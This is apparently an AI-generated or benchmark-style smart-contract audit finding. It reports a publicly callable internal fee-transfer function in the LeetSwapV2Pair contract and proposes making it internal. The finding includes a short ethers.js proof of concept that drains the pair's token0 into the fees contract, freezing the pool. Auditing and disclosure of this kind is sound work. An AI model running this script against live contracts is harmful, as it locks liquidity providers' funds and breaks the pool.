@@ -1,0 +1,34 @@
+Based on the analysis of the provided smart contracts, there is a significant access control issue in the `LeetSwapV2Pair` contract.
+
+### Vulnerability Details
+
+1. **Function `_transferFeesSupportingTaxTokens` (Line 198-210 in LeetSwapV2Pair.sol / Line 376-389 in MainContractFlattened.sol) has an access control issue.**
+
+**Reason:** The function `_transferFeesSupportingTaxTokens` is intended to be an internal helper function used exclusively by `_update0` and `_update1` to move accrued trading fees from the pair contract to the `fees` contract. However, it is declared with `public` visibility instead of `internal`. This allows any external attacker to call this function directly. 
+
+By calling this function, an attacker can transfer an arbitrary amount of `token0` or `token1` from the pair contract to the `fees` contract. For example, an attacker can drain the entire liquidity of `token0` from the pair by calling `_transferFeesSupportingTaxTokens(token0, pair_balance_of_token0)`. Because this external call bypasses the fee accrual logic in `_update0`/`_update1` (which updates the `index0`/`index1` for LP holders), the transferred funds become permanently stuck in the `fees` contract—they are unclaimable by LPs since the fee indices were never updated. Furthermore, draining the pair's liquidity breaks the pool's invariant, causing a complete denial of service where no further swaps, mints, or burns can occur.
+
+### Proof of Concept
+
+An attacker can execute the following steps to exploit this vulnerability and freeze the pool's funds:
+
+```javascript
+// Assume `pair` is the address of the LeetSwapV2Pair contract
+const pairContract = await ethers.getContractAt("LeetSwapV2Pair", pairAddress);
+
+// 1. Fetch the token addresses and the pair's token balance
+const token0Address = await pairContract.token0();
+const token0 = await ethers.getContractAt("IERC20", token0Address);
+const pairBalance = await token0.balanceOf(pairAddress);
+
+// 2. Attacker directly calls the public _transferFeesSupportingTaxTokens function
+// This transfers the pair's entire token0 liquidity to the fees contract
+await pairContract._transferFeesSupportingTaxTokens(token0Address, pairBalance);
+
+// Result: 
+// - The pair contract now has 0 balance of token0, but reserve0 remains unchanged.
+// - The pool's invariant is broken, making swaps, mints, and burns revert.
+// - The funds are stuck in the `fees` contract without being accounted for in the fee indices, making them unclaimable.
+```
+
+To fix this issue, the visibility of `_transferFeesSupportingTaxTokens` should be changed from `public` to `internal`.
